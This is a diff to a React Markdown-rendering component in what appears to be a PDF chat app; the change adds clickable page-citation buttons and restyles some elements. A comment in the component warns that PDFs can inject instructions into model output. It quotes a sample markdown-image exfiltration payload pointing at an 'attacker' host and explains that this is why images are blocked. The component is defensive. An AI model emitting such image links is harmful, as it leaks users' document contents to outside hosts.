@@ -2,6 +2,7 @@
 import type { ComponentProps, ElementType } from "react";
 import Markdown, { type Components } from "react-markdown";
 import remarkGfm from "remark-gfm";
+import { CITATION_HREF, linkCitations } from "@/lib/citations";
 
 // Renders Tag with fixed classes, dropping the hast `node` prop react-markdown passes in.
 function styled<T extends ElementType>(Tag: T, className: string) {
@@ -20,13 +21,9 @@ const components: Components = {
   h1: styled("h3", "mb-2 mt-3 text-base font-semibold first:mt-0"),
   h2: styled("h3", "mb-2 mt-3 text-base font-semibold first:mt-0"),
   h3: styled("h4", "mb-1 mt-3 font-semibold first:mt-0"),
-  a: ({ node, ...props }) => {
-    void node;
-    return <a className="text-indigo-600 underline underline-offset-2" target="_blank" rel="noopener noreferrer nofollow" {...props} />;
-  },
-  blockquote: styled("blockquote", "mb-2 border-l-2 border-slate-300 pl-3 text-slate-600"),
-  code: styled("code", "rounded bg-slate-200 px-1 py-0.5 font-mono text-[0.85em]"),
-  pre: styled("pre", "mb-2 overflow-x-auto rounded bg-slate-900 p-3 text-slate-100 [&_code]:bg-transparent [&_code]:p-0"),
+  blockquote: styled("blockquote", "mb-2 border-l-2 border-line-strong pl-3 text-ink-2"),
+  code: styled("code", "rounded bg-subtle px-1 py-0.5 font-mono text-[0.85em]"),
+  pre: styled("pre", "mb-2 overflow-x-auto rounded-lg border border-line bg-subtle p-3 [&_code]:bg-transparent [&_code]:p-0"),
   table: ({ node, ...props }) => {
     void node;
     return (
@@ -35,18 +32,44 @@ const components: Components = {
       </div>
     );
   },
-  th: styled("th", "border border-slate-300 bg-slate-100 px-2 py-1 font-semibold"),
-  td: styled("td", "border border-slate-300 px-2 py-1 align-top"),
+  th: styled("th", "border border-line bg-subtle px-2 py-1 font-semibold"),
+  td: styled("td", "border border-line px-2 py-1 align-top"),
 };
 
 // Model output is untrusted: a PDF can carry instructions that steer the answer. Raw HTML is
 // dropped, URLs go through react-markdown's safe default (no javascript:), and images are not
 // rendered at all, since ![](https://attacker/?q=<document text>) would leak data on load.
-export default function MarkdownMessage({ content }: { content: string }) {
+export default function MarkdownMessage({ content, onCite }: { content: string; onCite?: (page: number) => void }) {
+  const withCitations: Components = {
+    ...components,
+    a: ({ node, href, children, ...props }) => {
+      void node;
+      const page = href ? CITATION_HREF.exec(href)?.[1] : undefined;
+      if (page && onCite) {
+        return (
+          <button
+            type="button"
+            onClick={() => onCite(Number(page))}
+            aria-label={`Buka halaman ${page} di dokumen`}
+            className="mx-0.5 inline-flex items-center rounded border border-brand-line bg-brand-soft px-1.5 align-baseline font-mono text-[11px] font-semibold text-brand-ink transition-colors hover:bg-brand-tint"
+          >
+            {children}
+          </button>
+        );
+      }
+      if (page) return <span className="font-mono text-[11px] font-semibold text-brand-ink">{children}</span>;
+      return (
+        <a className="text-brand-ink underline underline-offset-2" target="_blank" rel="noopener noreferrer nofollow" href={href} {...props}>
+          {children}
+        </a>
+      );
+    },
+  };
+
   return (
     <div className="text-sm leading-relaxed break-words">
-      <Markdown remarkPlugins={[remarkGfm]} components={components} skipHtml disallowedElements={["img"]}>
-        {content}
+      <Markdown remarkPlugins={[remarkGfm]} components={withCitations} skipHtml disallowedElements={["img"]}>
+        {linkCitations(content)}
       </Markdown>
     </div>
   );
